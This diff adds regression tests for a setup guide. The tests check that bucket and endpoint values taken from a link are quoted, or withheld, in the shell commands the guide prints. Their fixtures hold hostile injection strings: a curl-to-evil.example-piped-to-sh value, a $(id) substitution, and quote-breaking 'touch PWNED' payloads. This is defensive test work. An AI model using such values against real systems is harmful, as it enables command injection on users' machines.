@@ -198,3 +198,84 @@ describe('SetupGuide — Generic', () => {
     cleanup();
   });
 });
+
+// BUCK-05 (code exam 2026-12-25): the bucket and endpoint can come from a link (#bucket=,
+// #endpoint=), and the guide puts them into commands people copy into a shell. Every such
+// value must sit inside single quotes, so a crafted link cannot add a command of its own.
+describe('SetupGuide — link values are quoted in every command (BUCK-05)', () => {
+  const bucket = 'x;curl${IFS}evil.example|sh';
+  const endpoint = 'https://s3.example.com/$(id)';
+  const providers = [
+    PROVIDERS.B2,
+    PROVIDERS.R2,
+    PROVIDERS.WASABI,
+    PROVIDERS.AWS,
+    PROVIDERS.DO_SPACES,
+    PROVIDERS.MINIO,
+    PROVIDERS.GENERIC,
+  ];
+
+  for (const provider of providers) {
+    test(`${provider}: no bucket or endpoint text outside single quotes`, () => {
+      const { queryAll, cleanup } = mount(h(SetupGuide, { provider, endpoint, bucket, keyId: '' }));
+      const lines = queryAll('pre')
+        .flatMap((pre) => pre.textContent.split('\n'))
+        .filter((line) => !line.trimStart().startsWith('#'));
+      cleanup();
+      const bare = lines.filter((line) => {
+        const unquoted = line.replace(/'[^']*'/g, '');
+        return unquoted.includes('curl') || unquoted.includes('$(id)');
+      });
+      assert.deepEqual(bare, []);
+      // Wasabi's guide prints no bucket (it needs no CORS command); every other one shows its
+      // placeholder in place of a value it won't print (QA f2), quoted like any value.
+      if (provider !== PROVIDERS.WASABI) {
+        assert.ok(
+          lines.some((line) => line.includes("'<your-bucket>'")),
+          'the placeholder appears, quoted, in place of the value',
+        );
+      }
+    });
+  }
+});
+
+// QA f2 on !33: POSIX quoting ('\'') does not hold in PowerShell, which the guide's own
+// Windows step implies people use, and PowerShell also ends a quoted word at a curly quote.
+// So a bucket or endpoint with a character outside the names providers allow is not printed
+// at all: the guide shows its placeholder instead.
+describe('SetupGuide — values outside a name’s characters are not printed (QA f2)', () => {
+  const hostile = [
+    { bucket: "x'; touch PWNED; echo '", endpoint: 'https://s3.example.com' },
+    { bucket: 'x’; touch PWNED; echo ’', endpoint: 'https://s3.example.com' },
+    { bucket: 'my-bucket', endpoint: "https://s3.example.com/a'; touch PWNED; echo '" },
+  ];
+  for (const provider of [PROVIDERS.B2, PROVIDERS.AWS, PROVIDERS.GENERIC]) {
+    for (const props of hostile) {
+      test(`${provider}: ${JSON.stringify(props)}`, () => {
+        const { queryAll, cleanup } = mount(h(SetupGuide, { provider, keyId: '', ...props }));
+        const text = queryAll('pre')
+          .map((pre) => pre.textContent)
+          .join('\n');
+        cleanup();
+        assert.ok(!text.includes('PWNED'), 'the value is not printed');
+      });
+    }
+  }
+
+  test('ordinary names, with dots, underscores, capitals and a port, are still printed', () => {
+    const { queryAll, cleanup } = mount(
+      h(SetupGuide, {
+        provider: PROVIDERS.GENERIC,
+        bucket: 'Legacy_Bucket.name-1',
+        endpoint: 'https://minio.local:9000/path',
+        keyId: '',
+      }),
+    );
+    const text = queryAll('pre')
+      .map((pre) => pre.textContent)
+      .join('\n');
+    cleanup();
+    assert.ok(text.includes("'Legacy_Bucket.name-1'"));
+    assert.ok(text.includes("'https://minio.local:9000/path'"));
+  });
+});
